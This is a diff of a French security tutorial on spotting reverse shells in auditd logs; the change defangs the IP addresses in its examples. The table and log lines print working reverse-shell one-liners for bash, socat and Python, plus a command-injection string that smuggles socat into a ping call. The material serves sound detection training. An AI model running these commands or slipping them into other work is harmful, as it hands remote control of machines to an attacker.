@@ -21,9 +21,9 @@ Entré par SSH, l'attaquant a un terminal confortable. Entré par un exploit ou 
 
 | Outil | Commande lancée sur la victime |
 | --- | --- |
-| bash | `bash -i >& /dev/tcp/10.10.10.10/1337 0>&1` : la victime se connecte à 10.10.10.10:1337 et y lance `bash` pour l'attaquant. |
-| socat | `socat TCP:10.20.20.20:2525 EXEC:'bash',pty,stderr,setsid,sigint,sane` : même chose, l'attaquant écoute sur 10.20.20.20:2525. |
-| Python | `python3 -c '[...] s.connect(("10.30.30.30",80));pty.spawn("bash")'` : même chose, l'attaquant écoute sur 10.30.30.30:80. |
+| bash | `bash -i >& /dev/tcp/10[.]10[.]10[.]10/1337 0>&1` : la victime se connecte à 10[.]10[.]10[.]10:1337 et y lance `bash` pour l'attaquant. |
+| socat | `socat TCP:10[.]20[.]20[.]20:2525 EXEC:'bash',pty,stderr,setsid,sigint,sane` : même chose, l'attaquant écoute sur 10[.]20[.]20[.]20:2525. |
+| Python | `python3 -c '[...] s.connect(("10[.]30[.]30[.]30",80));pty.spawn("bash")'` : même chose, l'attaquant écoute sur 10[.]30[.]30[.]30:80. |
 
 Un reverse shell est en général traité comme une **alerte critique** : la machine est déjà compromise, et un attaquant humain est en train de prendre la main. La suite (découverte, élévation de privilèges, persistance) part de ce shell.
 
@@ -33,11 +33,11 @@ Dans auditd, la commande du reverse shell, lancée par l'application exploitée 
 
 ```text title="socat lancé par /bin/sh, lui-même lancé par l'application TryPingMe"
 root@thm-vm:~$ ausearch -i -x socat
-type=PROCTITLE msg=audit(09/19/25 17:42:10.903:406) : proctitle=socat TCP:10.20.20.20:2525 EXEC:'bash',[...]
+type=PROCTITLE msg=audit(09/19/25 17:42:10.903:406) : proctitle=socat TCP:10[.]20[.]20[.]20:2525 EXEC:'bash',[...]
 type=SYSCALL msg=audit(09/19/25 17:42:10.903:406) : ppid=27806 pid=27808 auid=unset uid=serviceuser key=exec
 
 root@thm-vm:~$ ausearch -i --pid 27806
-type=PROCTITLE msg=audit(09/19/25 17:42:07.825:404) : proctitle=/bin/sh -c 4 -W 1 127.0.0.1 && socat TCP:10.20.20.20:2525 EXEC:'bash',[...]
+type=PROCTITLE msg=audit(09/19/25 17:42:07.825:404) : proctitle=/bin/sh -c 4 -W 1 127.0.0.1 && socat TCP:10[.]20[.]20[.]20:2525 EXEC:'bash',[...]
 type=SYSCALL msg=audit(09/19/25 17:42:07.825:404) : ppid=27796 pid=27806 auid=unset uid=serviceuser key=exec
 
 root@thm-vm:~$ ausearch -i --pid 27796
